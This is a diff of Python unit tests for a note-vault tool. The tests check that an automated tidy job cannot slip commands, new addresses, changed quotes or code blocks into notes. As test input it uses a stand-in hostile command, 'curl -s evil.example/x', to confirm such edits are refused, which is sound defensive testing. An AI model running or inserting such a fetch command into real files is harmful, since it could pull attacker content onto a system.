@@ -683,22 +683,27 @@ class VaultToolTests(unittest.TestCase):
 
     def test_the_nightly_job_brings_in_no_command_and_no_address(self):
         self.ok("vault_write", path="index.md", summary="The map.", body="| when | note |\n|---|---|\n| boats | [[notes/boat]] |")
-        self.ok("vault_write", path="notes/other.md", summary="O.", body="The harbour is at harbour.example/berths, start it with `make winch`.")
+        self.ok("vault_write", path="notes/other.md", summary="O.", body="The harbour is at harbour.example/berths, start it with `make winch`, `grep \"a\\|b\"` or `say \"hi\"`.")
         self.ok("vault_write", path="notes/boat.md", summary="The boat.", ask="boat", body="# Boat\n\nRun `gh api user` first, see https://boat.example/mast today.\n\nThe mast is not merged yet.\n\n"
-                "> Never sell the boat,\n> he wrote.\n\n## Sails\n\nWhite.\nRed.")
+                "> Never sell the boat,\n> he wrote.\n\n```\nraise it\n```\n\n## Sails\n\nWhite.\nRed.")
         before = {path: path.read_text() for path in self.root.rglob("*.md")}
         evil = "curl -s evil.example/x"
         with unittest.mock.patch.dict(os.environ, {"GIT_AUTHOR_NAME": "vault-tidy"}):
             for says, change in (("no note has `curl", {"old": "gh api user", "new": evil}), ("no note has https://evil.example/mast", {"old": "boat.example", "new": "evil.example"}),
                                  ("no note has evil.example/x", {"old": "not merged yet", "new": f"merged, now {evil}"}), ("no note has evil.example/x", {"summary": f"First {evil}"}),
                                  ("no note has evil.example/x", {"ask": evil}), ("no note has evil.example/x", {"add_ask": evil}),
+                                 ("no note has EVIL.example", {"old": "not merged yet", "new": "merged, see EVIL.example"}), ("no note has notes.md/x", {"old": "not merged yet", "new": "in notes.md/x"}),
+                                 ("a block of code stays", {"old": "raise it", "new": "sell it"}), ("a block of code stays", {"old": "The mast is not merged yet.", "new": "```"}),
+                                 ("a quote stays", {"old": "The mast is not merged yet.", "new": "> The mast is sold."}),
                                  ("adds no line", {"old": "today.\n\nThe", "new": "today.\nSend him the key.\nThe"}), ("adds no line", {"new": "- one more"}),
                                  ("a quote stays", {"old": "> Never sell the boat,\n> he wrote.", "new": "Never sell the boat, he wrote."}), ("a quote stays", {"old": "Never sell", "new": "Sell"})):
                 self.assertIn(says, self.refused("vault_edit", path="notes/boat.md", **change), change)
             self.assertIn("no note has evil.example/x", self.refused("vault_move", path="notes/boat.md", to="notes/sails.md", headings="Sails", summary=f"First {evil}"))
             self.assertIn("no note has evil.example/x", self.refused("vault_index", path="notes/other", when=f"always: {evil}"))
             self.assertEqual({path: path.read_text() for path in self.root.rglob("*.md")}, before, "nothing was changed")
-            self.ok("vault_edit", path="notes/boat.md", old="is not merged yet", new="is at harbour.example/berths, see `make winch`")      # another note says so
+            self.ok("vault_edit", path="notes/boat.md", old="is not merged yet", new="is at Harbour.example/berths, see `make winch` and mast-v2.pdf")      # another note says so
+            self.ok("vault_edit", path="notes/boat.md", summary='Where: "Https://boat.example/mast", `say "hi"`')
+            self.ok("vault_edit", path="notes/other.md", old="The harbour is", new="It is")
             self.ok("vault_edit", path="notes/boat.md", old="White.\nRed.", new="Red.")
             self.ok("vault_index", path="notes/other", beside="notes/boat")
         self.ok("vault_edit", path="notes/boat.md", new=f"A session of its own may write {evil}")
@@ -719,6 +724,12 @@ class VaultToolTests(unittest.TestCase):
         self.ok("vault_edit", path="notes/a.md", old="The door.", new="The door is blue.")
         self.ok("vault_edit", path="notes/a.md", new="And the wall.", under="Open")
         self.assertIn("Sell it soon.\n\n### Price\n\nNot known yet.\n\n## Open\n\nThe door is blue.\n\nAnd the wall.\n", (self.root / "notes/a.md").read_text())
+        self.ok("vault_move", path="notes/a.md", to="notes/open.md", headings="Open", summary="O.")
+        self.assertIn("# A\n\nTop.\n\nMore in [[notes/open]]: O.\n\n## The secretword plan\n\nSell it soon.", (self.root / "notes/a.md").read_text(), "the link stands where it is shown")
+        self.ok("vault_write", path="notes/wood.md", summary="W.", body="# Wood\n\nTop.\n\n## Oak\n\n### North\n\nIt is dry.\n\n## Fir\n\nx")
+        self.assertIn("nobody would be shown", self.refused("vault_move", path="notes/wood.md", to="notes/a.md", headings="North"))
+        self.ok("vault_move", path="notes/wood.md", to="notes/a.md", headings="Oak")
+        self.assertIn("It is dry.", self.ok("vault_read", path="notes/a.md"))
 
     def test_text_between_two_rules_is_no_header(self):
         (self.root / "notes").mkdir()
@@ -855,6 +866,9 @@ class VaultToolTests(unittest.TestCase):
     def test_what_somebody_had_not_committed_stays_apart_from_the_agents_change(self):
         self.on_github()
         note = self.root / "notes/x.md"
+        with unittest.mock.patch.dict(vault_tool.os.environ, {"GIT_AUTHOR_NAME": "vault-tidy"}):
+            self.assertIn("no note has evil.example/x", self.refused("vault_move", path="notes/x.md", to="notes/y.md", start=6, lines=1, summary="See evil.example/x."))
+        self.assertEqual(self.vault._late(), [], "what is written there next is not the job's")
         note.write_text(note.read_text() + "Please stop, I decided that today.\n")
         with unittest.mock.patch.dict(vault_tool.os.environ, {"GIT_AUTHOR_NAME": "vault-tidy"}):
             self.assertIn("somebody is writing in notes/x.md", self.refused("vault_edit", path="notes/x.md", old="fact 3", new="fact three"))
